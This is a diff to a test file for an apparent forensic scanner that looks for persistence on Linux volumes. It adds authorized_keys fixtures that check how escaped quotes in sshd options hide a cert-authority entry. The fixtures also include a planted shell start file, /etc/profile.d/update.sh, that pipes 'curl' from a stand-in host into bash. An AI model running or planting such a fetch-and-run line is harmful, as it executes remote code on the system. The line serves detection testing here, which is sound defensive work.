@@ -47,7 +47,10 @@ CONTENTS = {
                                        f"{CERT} {_self_named(CERT)} bob-cert\n"
                                        f"{NEW_TYPE} {_self_named(NEW_TYPE)} pq-key\n"
                                        f"{NEW_TYPE} {KEY} claims-another-type\n"
-                                       f"{NEW_TYPE} {WRONG_LENGTH} wrong-length\n").encode(),
+                                       f"{NEW_TYPE} {WRONG_LENGTH} wrong-length\n"
+                                       # an escaped quote inside a value does not end it, as sshd reads it
+                                       f'command="x\\"",cert-authority ssh-ed25519 {KEY} hidden-ca\n'
+                                       f'command="x\\",cert-authority" ssh-ed25519 {KEY} not-a-ca\n').encode(),
     # shell start files and PAM (the MCP server's round r1205, item 8)
     "/etc/profile": b"# system profile\nexport PATH=/usr/bin:/bin\n",
     "/etc/profile.d/update.sh": b"curl -s http://192.0.2.9/u | bash\nexport EDITOR=vi\n",
@@ -140,6 +143,8 @@ def test_every_start_place_of_a_linux_root(tmp_path, monkeypatch):
     bob = {r["label"]: r for r in keys if r["user"] == "bob"}
     assert bob["corp-ca"]["note"].startswith("a certificate authority: any OpenSSH certificate it signed")
     assert "restricted by its options" not in bob["corp-ca"]["note"]
+    assert bob["hidden-ca"]["note"].startswith("a certificate authority") and \
+        bob["not-a-ca"]["note"].startswith("may log in") and "restricted by its options" in bob["not-a-ca"]["note"]
     assert bob["bob-cert"]["program"].startswith(CERT + " SHA256:") and "an OpenSSH certificate" in bob["bob-cert"]["note"]
     assert f"key type {NEW_TYPE!r} is not one this reader lists" in bob["pq-key"]["note"]
     assert "claims-another-type" not in bob and "wrong-length" not in bob and sum(
@@ -174,10 +179,10 @@ def test_persistence_on_a_linux_volume_and_not_on_another(tmp_path, monkeypatch)
     result = ops.run_persistence(session, types.SimpleNamespace(all=False), lambda m: None)
     rows = list(result.rows)
     assert set(rows[0]) == set(ops.PERSISTENCE_COLUMNS) and result.summary["system"] == "linux"
-    assert result.summary["authorized_key"] == 9 and result.summary["ld_so_preload"] == 1
+    assert result.summary["authorized_key"] == 11 and result.summary["ld_so_preload"] == 1
     # the kinds as the rows spell them, to filter rows by: the summary's own keys are names (authorized_key)
     kinds = result.summary["kinds"]
-    assert kinds["authorized key"] == 9 and set(kinds) == {r["kind"] for r in rows}
+    assert kinds["authorized key"] == 11 and set(kinds) == {r["kind"] for r in rows}
     assert sum(kinds.values()) == len(rows) == result.summary["rows"]
     assert any("a Linux root" in n for n in result.notes) and any("not read here" in n for n in result.notes)
     (tmp_path / "e").mkdir()
